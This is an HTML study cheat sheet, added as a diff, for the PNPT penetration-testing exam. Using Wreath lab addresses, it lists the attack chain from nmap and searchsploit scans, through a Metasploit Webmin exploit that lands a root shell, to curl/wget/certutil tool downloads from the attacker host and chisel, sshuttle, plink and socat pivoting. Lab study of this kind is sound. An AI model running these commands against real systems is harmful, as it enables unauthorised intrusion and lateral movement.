@@ -1,0 +1,324 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PNPT Pivot Playbook — Command Cheat Sheet</title>
+<style>
+  :root{
+    --bg:#0b1220; --panel:#111c2e; --panel2:#0e1826; --ink:#e6edf5; --muted:#93a4bb;
+    --teal:#14b8a6; --teal-d:#0f766e; --purple:#a78bfa; --amber:#f59e0b; --red:#f87171;
+    --green:#34d399; --blue:#60a5fa; --line:#1e2d44; --code:#0a1120;
+  }
+  *{box-sizing:border-box}
+  html{scroll-behavior:smooth}
+  body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif;
+    background:radial-gradient(1200px 600px at 70% -10%,#14233b 0%,var(--bg) 55%);color:var(--ink);line-height:1.55;}
+  .wrap{max-width:1080px;margin:0 auto;padding:26px 18px 80px;}
+  .hero{border:1px solid var(--line);border-radius:18px;background:linear-gradient(135deg,#102235,#0c1626);padding:28px 26px;position:relative;overflow:hidden;}
+  .hero:before{content:"";position:absolute;inset:0;background:radial-gradient(500px 180px at 85% 0%,rgba(20,184,166,.18),transparent 70%);pointer-events:none;}
+  .tagpill{display:inline-block;font-size:12px;letter-spacing:.14em;text-transform:uppercase;color:var(--teal);border:1px solid var(--teal-d);border-radius:999px;padding:4px 12px;margin-bottom:12px;}
+  h1{margin:.1em 0;font-size:28px;letter-spacing:-.02em;}
+  .sub{color:var(--muted);font-size:15px;max-width:720px;}
+  /* quick nav */
+  .nav{display:flex;flex-wrap:wrap;gap:8px;margin-top:18px;}
+  .nav a{font-size:12px;color:var(--teal);border:1px solid var(--teal-d);border-radius:7px;padding:5px 10px;text-decoration:none;}
+  .nav a:hover{background:#13213550;}
+  /* phase */
+  .phase{margin-top:26px;border:1px solid var(--line);border-radius:14px;background:var(--panel2);overflow:hidden;}
+  .phase > h2{margin:0;padding:14px 18px;font-size:16px;background:linear-gradient(90deg,#132236,#0e1826);border-bottom:1px solid var(--line);}
+  .phase > h2 .n{display:inline-flex;width:26px;height:26px;border-radius:7px;background:var(--teal-d);color:#d7fff7;align-items:center;justify-content:center;font-weight:800;font-size:13px;margin-right:10px;}
+  .phase > h2 small{color:var(--muted);font-weight:400;font-size:12.5px;}
+  .cmds{padding:8px 16px 16px;}
+  .cmd{padding:13px 0;border-bottom:1px dashed var(--line);}
+  .cmd:last-child{border-bottom:0;}
+  pre{background:var(--code);border:1px solid var(--line);border-radius:9px;padding:10px 12px;overflow:auto;margin:0 0 7px;}
+  code{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:12.5px;color:#b9f5ea;}
+  .what{color:#cdd8e8;font-size:13.5px;margin:3px 0;}
+  .what b{color:var(--ink);}
+  .when{display:inline-block;font-size:11.5px;color:#aef0cf;background:#0f2a1e;border:1px solid #1d5a3e;border-radius:6px;padding:2px 9px;margin-top:4px;}
+  .when.w2{color:#ffd9a8;background:#2a200f;border-color:#5a4420;}
+  .when.w3{color:#ded6f5;background:#1a1435;border-color:#3a3160;}
+  .tip{margin:10px 16px 0;border-left:3px solid var(--amber);background:#2a200f40;border-radius:0 8px 8px 0;padding:8px 12px;font-size:12.5px;color:#f0e6d2;}
+  .tip b{color:var(--amber);}
+  .flagtable{width:100%;border-collapse:collapse;margin:4px 0 2px;font-size:12.5px;}
+  .flagtable td{padding:4px 8px;border-bottom:1px solid var(--line);vertical-align:top;}
+  .flagtable td:first-child{font-family:ui-monospace,Menlo,Consolas,monospace;color:var(--amber);width:130px;white-space:nowrap;}
+  .flagtable td:last-child{color:#cdd8e8;}
+  footer{margin-top:34px;text-align:center;color:var(--muted);font-size:12.5px;line-height:1.8;}
+  footer b{color:var(--teal);}
+
+  /* ---- PRINT: ink-friendly light version (Ctrl+P / Save as PDF) ---- */
+  @media print {
+    @page { margin: 12mm; }
+    html, body { background:#fff !important; color:#111 !important; }
+    body { line-height:1.4; font-size:11px; }
+    .wrap { max-width:none; padding:0; }
+    .hero { background:#fff !important; border:1px solid #ccc; padding:10px 12px; }
+    .hero:before { display:none; }
+    .tagpill { color:#0f766e; border-color:#0f766e; }
+    h1 { color:#111; font-size:21px; }
+    .sub { color:#333; }
+    .nav { display:none; }
+    .phase { background:#fff !important; border:1px solid #bbb; margin-top:12px; break-inside:avoid; page-break-inside:avoid; }
+    .phase > h2 { background:#eef2f5 !important; color:#0b2233; border-bottom:1px solid #bbb; font-size:13px; }
+    .phase > h2 .n { background:#0f766e; color:#fff; }
+    .phase > h2 small { color:#555; }
+    .cmd { break-inside:avoid; page-break-inside:avoid; border-bottom:1px dashed #ccc; }
+    pre { background:#f4f6f8 !important; border:1px solid #ccc; }
+    code { color:#0a3d36; }
+    .what, .what b { color:#222; }
+    .when { color:#0a5c37; background:#eafaf0; border-color:#9ad3b4; }
+    .when.w2 { color:#8a5a10; background:#fdf4e3; border-color:#e0c48a; }
+    .when.w3 { color:#4a3a86; background:#f1ecfb; border-color:#c3b4e8; }
+    .tip { color:#4a3a10; background:#fdf7ea; border-left-color:#b45309; }
+    .tip b { color:#b45309; }
+    .flagtable td { border-bottom:1px solid #ddd; }
+    .flagtable td:first-child { color:#8a5a10; }
+    .flagtable td:last-child { color:#222; }
+    footer { color:#555; } footer b { color:#0f766e; }
+    a { color:#111; text-decoration:none; }
+  }
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <div class="hero">
+    <span class="tagpill">PNPT · Exam Quick-Reference</span>
+    <h1>Pivot Playbook — Command Cheat Sheet</h1>
+    <p class="sub">The full attack chain in order: orient → scan → foothold → transfer → pivot → enumerate the hidden network. Every command with <b style="color:var(--teal)">what it does</b> and <b style="color:var(--teal)">when to use it</b>. Target IPs below are the Wreath lab's — swap in your own.</p>
+    <div class="nav">
+      <a href="#p0">0 · Orient</a><a href="#p1">1 · Scan</a><a href="#p2">2 · Research</a><a href="#p3">3 · Foothold</a>
+      <a href="#p4">4 · Transfer</a><a href="#p5">5 · Pivot</a><a href="#p6">6 · Enumerate</a><a href="#p7">7 · Proxychains scan</a><a href="#p8">8 · Browser</a>
+    </div>
+  </div>
+
+  <!-- PHASE 0 -->
+  <div class="phase" id="p0">
+    <h2><span class="n">0</span>Orient — know where you are <small>&nbsp;do this first, and after every lab restart</small></h2>
+    <div class="cmds">
+      <div class="cmd">
+        <pre><code>ip a            # same as: ip addr</code></pre>
+        <div class="what">Lists your network interfaces + IPs. Find <b>tun0</b> — your IP on the target's VPN network.</div>
+        <span class="when">When: session start + after any box restart (tun0 can change = your LHOST)</span>
+      </div>
+      <div class="cmd">
+        <pre><code>hostname</code></pre>
+        <div class="what">Which machine is this shell on?</div>
+        <span class="when w2">When: unsure if you're on Kali or the pivot</span>
+      </div>
+      <div class="cmd">
+        <pre><code>id        # or: whoami</code></pre>
+        <div class="what">Who am I / what privilege? Look for <code>uid=0(root)</code>.</div>
+        <span class="when">When: right after landing a shell</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- PHASE 1 -->
+  <div class="phase" id="p1">
+    <h2><span class="n">1</span>Scan — find the open doors <small>&nbsp;two stages: find ports, then versions</small></h2>
+    <div class="cmds">
+      <div class="cmd">
+        <pre><code>nmap -p- --min-rate 10000 -oA full 10.200.180.200</code></pre>
+        <div class="what"><b>Stage 1 — fast full sweep</b> of all 65,535 ports.</div>
+        <span class="when w2">When: discover open ports. Note: can miss firewalled ports — never trust alone</span>
+      </div>
+      <div class="cmd">
+        <pre><code>nmap -sV -p 22,80,443,10000 10.200.180.200</code></pre>
+        <div class="what"><b>Stage 2 — version detection</b> on the open ports. Gives software + version → feeds searchsploit.</div>
+        <span class="when">When: after stage 1, to identify the exact service</span>
+      </div>
+      <table class="flagtable">
+        <tr><td>-sV</td><td>service/version detection</td></tr>
+        <tr><td>-p / -p-</td><td>specific ports / ALL 65,535 ports</td></tr>
+        <tr><td>-Pn</td><td>skip host-discovery ping (assume up)</td></tr>
+        <tr><td>-sn</td><td>ping sweep only — find live hosts, no port scan</td></tr>
+        <tr><td>-sT</td><td>TCP connect scan — REQUIRED through a proxy</td></tr>
+        <tr><td>-oN / -oA</td><td>save output (normal / all formats)</td></tr>
+      </table>
+    </div>
+  </div>
+
+  <!-- PHASE 2 -->
+  <div class="phase" id="p2">
+    <h2><span class="n">2</span>Research — version → exploit</h2>
+    <div class="cmds">
+      <div class="cmd">
+        <pre><code>searchsploit webmin 1.890</code></pre>
+        <div class="what">Search the local Exploit-DB for a known exploit matching the service + version.</div>
+        <span class="when">When: after nmap gives a version</span>
+      </div>
+      <div class="cmd">
+        <pre><code>searchsploit -x linux/webapps/47293.sh   # read it first</code></pre>
+        <div class="what">Open/examine the exploit before running it (is it the real exploit or just a checker?).</div>
+        <span class="when w2">When: always READ an exploit before firing it</span>
+      </div>
+      <div class="cmd">
+        <pre><code>search webmin          # inside msfconsole
+search cve:2019-15107</code></pre>
+        <div class="what">Find a Metasploit module by product name or CVE. Pick the row that matches your vector.</div>
+        <span class="when w3">When: you want a Metasploit module (don't memorize paths — search)</span>
+      </div>
+      <div class="tip"><b>PNPT rule:</b> Metasploit auto-exploitation is allowed on only ONE exam machine — do easy footholds manually, save the "Metasploit joker" for the hard box.</div>
+    </div>
+  </div>
+
+  <!-- PHASE 3 -->
+  <div class="phase" id="p3">
+    <h2><span class="n">3</span>Foothold — exploit to a shell <small>&nbsp;Metasploit example (Webmin)</small></h2>
+    <div class="cmds">
+      <div class="cmd">
+        <pre><code>msfconsole
+use exploit/linux/http/webmin_backdoor   # or: use &lt;number&gt;
+show options</code></pre>
+        <div class="what">Start Metasploit, load the module, see what it needs.</div>
+      </div>
+      <div class="cmd">
+        <pre><code>set RHOSTS 10.200.180.200     # target (Remote)
+set LHOST 10.250.180.10       # YOU (Local = tun0)
+set SSL true                  # if the service is HTTPS
+exploit</code></pre>
+        <table class="flagtable">
+          <tr><td>RHOSTS</td><td>Remote host = the target you attack</td></tr>
+          <tr><td>LHOST</td><td>Local host = you; MUST be tun0 on a multi-homed box</td></tr>
+          <tr><td>SSL true</td><td>target speaks HTTPS (e.g. Webmin :10000)</td></tr>
+        </table>
+        <span class="when">When: options set → fire. Webmin runs as root → lands root, no privesc</span>
+      </div>
+      <div class="cmd">
+        <pre><code>sessions -i 1     # interact with session 1
+id                # confirm uid=0(root)</code></pre>
+        <div class="what">Drop into the shell and confirm your privilege.</div>
+      </div>
+      <div class="tip"><b>"No session opened"?</b> Diagnose by elimination: swap the payload, then check <code>ip a</code> — LHOST must be <b>tun0</b>, not the internet-facing interface.</div>
+    </div>
+  </div>
+
+  <!-- PHASE 4 -->
+  <div class="phase" id="p4">
+    <h2><span class="n">4</span>Transfer files — Kali ↔ target <small>&nbsp;server always on Kali; direction = who downloads</small></h2>
+    <div class="cmds">
+      <div class="cmd">
+        <pre><code>python3 -m http.server 80        # on Kali, in the file's folder</code></pre>
+        <div class="what">Serve a file from Kali so the target can pull it.</div>
+        <span class="when">When: moving a tool (chisel, static nmap) onto the target</span>
+      </div>
+      <div class="cmd">
+        <pre><code>curl http://10.250.180.10/chisel -o /tmp/chisel    # CentOS = curl
+wget http://10.250.180.10/chisel -O /tmp/chisel    # Debian/Ubuntu</code></pre>
+        <div class="what"><b>Linux target pulls</b> the file. CentOS often has only <code>curl</code>, not <code>wget</code>.</div>
+        <span class="when w2">When: Kali → Linux target. Don't assume your tool exists — check</span>
+      </div>
+      <div class="cmd">
+        <pre><code>certutil -urlcache -split -f http://10.250.180.10/file.exe file.exe</code></pre>
+        <div class="what"><b>Windows target pulls</b> the file.</div>
+        <span class="when w3">When: Kali → Windows target</span>
+      </div>
+      <div class="cmd">
+        <pre><code>chmod +x /tmp/chisel        # add execute bit (= 1 in 4-2-1)
+ls -l /tmp/chisel           # confirm -rwx</code></pre>
+        <div class="what">A downloaded binary has no execute permission — add it before running.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- PHASE 5 -->
+  <div class="phase" id="p5">
+    <h2><span class="n">5</span>Pivot — tunnel into the hidden network <small>&nbsp;pick by the decision rule</small></h2>
+    <div class="cmds">
+      <div class="cmd">
+        <pre><code># chisel — reverse SOCKS proxy (the go-to; no SSH needed)
+chisel server -p 9999 --reverse                 # on KALI
+./chisel client 10.250.180.10:9999 R:socks      # on the PIVOT
+# → SOCKS proxy opens on Kali 127.0.0.1:1080</code></pre>
+        <div class="what">Server on Kali, client on the pivot dials back out → SOCKS proxy on your Kali.</div>
+        <span class="when">When: no SSH to the pivot (e.g. web shell) — most common</span>
+      </div>
+      <div class="cmd">
+        <pre><code># point proxychains at the proxy, then drive tools
+# edit /etc/proxychains.conf  →  socks5  127.0.0.1  1080
+proxychains nmap -sT -Pn -p 80,445,3389 10.200.180.150</code></pre>
+        <div class="what">proxychains pushes any tool down the SOCKS pipe into the hidden network.</div>
+        <span class="when w2">When: using chisel/ssh -D SOCKS proxies. IP is 127.0.0.1 = Kali localhost</span>
+      </div>
+      <div class="cmd">
+        <pre><code># sshuttle — VPN over SSH (no proxychains)
+sshuttle -r user@10.200.180.200 10.200.180.0/24 -x 10.200.180.200
+sshuttle -r user@pivot --ssh-cmd "ssh -i key" 10.200.180.0/24</code></pre>
+        <div class="what">Transparent VPN — tools reach the subnet directly, no proxychains prefix.</div>
+        <span class="when w3">When: you HAVE SSH to a Linux pivot. -x excludes the pivot (Broken Pipe fix)</span>
+      </div>
+      <div class="cmd">
+        <pre><code># plink — SSH tunnel FROM a Windows pivot
+plink.exe -ssh -l user -pw pass -R 9050:TARGET:3389 10.250.180.10
+# socat — relay one port through the pivot
+socat TCP-LISTEN:8000,fork TCP:10.200.180.150:80</code></pre>
+        <div class="what"><b>plink</b> = SSH tunnelling on Windows (no native ssh). <b>socat</b> = dumb relay for one port.</div>
+        <span class="when w3">plink: Windows pivot &nbsp;·&nbsp; socat: relay a single port/shell</span>
+      </div>
+      <div class="tip"><b>Decision:</b> Windows pivot → <b>plink</b> · relay one port → <b>socat</b> · no SSH → <b>chisel</b> · have SSH + Linux → <b>sshuttle</b>.</div>
+    </div>
+  </div>
+
+  <!-- PHASE 6 -->
+  <div class="phase" id="p6">
+    <h2><span class="n">6</span>Enumerate the internal net — FROM the pivot <small>&nbsp;fast, native scanning</small></h2>
+    <div class="cmds">
+      <div class="cmd">
+        <pre><code># upload a STATIC nmap (minimal boxes have no nmap), then:
+./nmap-RED -sn 10.200.180.1-255 -oN sweep.txt</code></pre>
+        <div class="what"><b>Ping sweep</b> — find which hosts are alive on the hidden subnet.</div>
+        <span class="when">When: from a rooted pivot, discover the hidden machines</span>
+      </div>
+      <div class="cmd">
+        <pre><code>./nmap-RED -p1-15000 10.200.180.150 -oN gitserv.txt</code></pre>
+        <div class="what"><b>Port scan</b> a live internal host for its open ports.</div>
+        <span class="when w2">When: an "all ports below X" question — scan the real range, not top-ports</span>
+      </div>
+      <div class="tip"><b>Scope rule:</b> exclude infrastructure IPs (<code>.1</code> cloud / <code>.250</code> VPN) and your own pivot — they're out of scope.</div>
+    </div>
+  </div>
+
+  <!-- PHASE 7 -->
+  <div class="phase" id="p7">
+    <h2><span class="n">7</span>Scan THROUGH proxychains — from Kali <small>&nbsp;when there's no nmap on the pivot</small></h2>
+    <div class="cmds">
+      <div class="cmd">
+        <pre><code>proxychains nmap -sT -Pn -p 80,445,3389,5985 10.200.180.150</code></pre>
+        <div class="what">Scan a hidden host from Kali, through the SOCKS tunnel.</div>
+        <table class="flagtable">
+          <tr><td>-sT</td><td>MANDATORY — SOCKS carries only complete TCP connections, not raw SYN</td></tr>
+          <tr><td>-Pn</td><td>MANDATORY — ICMP can't cross SOCKS; without it the host reads as "down"</td></tr>
+          <tr><td>short -p list</td><td>every port = a full tunneled connection; never -p- through a proxy</td></tr>
+        </table>
+        <span class="when w2">When: scanning an internal host from Kali via chisel/SOCKS</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- PHASE 8 -->
+  <div class="phase" id="p8">
+    <h2><span class="n">8</span>Reach an internal web app — in the browser</h2>
+    <div class="cmds">
+      <div class="cmd">
+        <pre><code># FoxyProxy (Firefox): add proxy → SOCKS5, 127.0.0.1, port 1080 → enable
+# then browse:
+http://10.200.180.150/</code></pre>
+        <div class="what">Route Firefox through the same SOCKS proxy, then open the internal web service.</div>
+        <span class="when">When: an internal host runs a web app you need to see/log into</span>
+      </div>
+      <div class="tip"><b>Then:</b> identify the app → try default creds → <code>searchsploit &lt;app&gt;</code> → exploit. For a reverse shell back through a firewalled target, sshuttle or a forwarded port is more reliable than a raw callback.</div>
+    </div>
+  </div>
+
+  <footer>
+    <div><b>PNPT Pivot Playbook</b> · full attack chain command reference · part of the PNPT-Prep study series</div>
+    <div>Built by <b>Red</b> for hands-on PNPT study · built with AI assistance</div>
+    <div>Licensed under <b>CC BY-NC 4.0</b> — free to use &amp; share with credit, not for sale · <b>No real exam content (NDA)</b> · Generic methodology only</div>
+  </footer>
+
+</div>
+</body>
+</html>
